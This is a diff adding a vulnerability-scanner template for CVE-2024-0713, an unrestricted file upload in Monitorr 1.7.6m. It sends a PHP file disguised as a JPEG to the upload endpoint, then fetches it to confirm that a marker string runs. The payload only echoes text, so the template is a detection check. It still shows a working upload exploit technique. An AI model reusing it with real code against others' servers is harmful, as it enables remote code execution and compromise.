@@ -1,0 +1,51 @@
+id: monitorr-file-upload
+name: Monitorr Services Configuration - Arbitrary File Upload
+author: DhiyaneshDK
+severity: high
+description: 'A vulnerability was found in Monitorr 1.7.6m. It has been declared as critical. Affected by this vulnerability is an unknown functionality of the file /assets/php/upload.php of the component Services Configuration. The manipulation of the argument fileToUpload leads to unrestricted upload. The attack can be launched remotely. The exploit has been disclosed to the public and may be used. The associated identifier of this vulnerability is VDB-251539. NOTE: The vendor was contacted early about this disclosure but did not respond in any way.'
+tags:
+- file-upload
+- intrusive
+- monitorr
+- vuln
+- nuclei
+references:
+- https://github.com/Tropinene/Yscanner
+- https://github.com/fkie-cad/nvd-json-data-feeds
+- https://nvd.nist.gov/vuln/detail/CVE-2024-0713
+info:
+  cwe-id: CWE-434
+  cvss-score: 8.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H
+  remediation: 'Upgrade to the latest patched version of Monitorr or apply vendor-provided security updates.
+
+    '
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  file: tuvcm
+requests:
+- raw:
+  - "POST /assets/php/upload.php HTTP/1.1\nHost: {{Host}}\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryaquxwjsn\n\n------WebKitFormBoundaryaquxwjsn\nContent-Disposition: form-data; name=\"fileToUpload\"; filename=\"tuvcm.php\"\nContent-Type: image/jpeg\n\n����\0\x10JFIF\0\x01\x01\0\0\x01\0\x01\0\0��\0C\0\b\x06\x06\a\x06\x05\b\a\a\a\t\t\b\n\f\x14\r\f\v\v\f\x19\x12\x13\x0F\x14\x1D\x1A\x1F\x1E\x1D\x1A\x1C\x1C $.' \",#\x1C\x1C(7),01444\x1F'9=82<.342��\0C\x01\t\t\t\f\v\f\x18\r\r\x182!\x1C!22222222222222222222222222222222222222222222222222��\0\x11\b\0\x01\0\x01\x03\x01\"\0\x02\x11\x01\x03\x11\x01��\0\x1F\0\0\x01\x05\x01\x01\x01\x01\x01\x01\0\0\0\0\0\0\0\0\x01\x02\x03\x04\x05\x06\a\b\t\n\v��\0�\x10\0\x02\x01\x03\x03\x02\x04\x03\x05\x05\x04\x04\0\0\x01}\x01\x02\x03\0\x04\x11\x05\x12!1A\x06\x13Qa\a\"q\x142���\b#B��\x15R��$3br�\t\n\x16\x17\x18\x19\x1A%&'()*456789:CDEFGHIJSTUVWXYZcdefghijstuvwxyz���������������������������������������������������������������������������\0\x1F\x01\0\x03\x01\x01\x01\x01\x01\x01\x01\x01\x01\0\0\0\0\0\0\x01\x02\x03\x04\x05\x06\a\b\t\n\v��\0�\x11\0\x02\x01\x02\x04\x04\x03\x04\a\x05\x04\x04\0\x01\x02w\0\x01\x02\x03\x11\x04\x05!1\x06\x12AQ\aaq\x13\"2�\b\x14B����\t#3R�\x15br�\n\x16$4�%�\x17\x18\x19\x1A&'()*56789:CDEFGHIJSTUVWXYZcdefghijstuvwxyz��������������������������������������������������������������������������\0\f\x03\x01\0\x02\x11\x03\x11\0?\0���(�\x0F��<?php
+    echo 'xxxxxxatfersotg';?>\n------WebKitFormBoundaryaquxwjsn--"
+  redirects: false
+- raw:
+  - 'GET /assets/data/usrimg/tuvcm.php HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - atfersotg
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "has been uploaded to:")
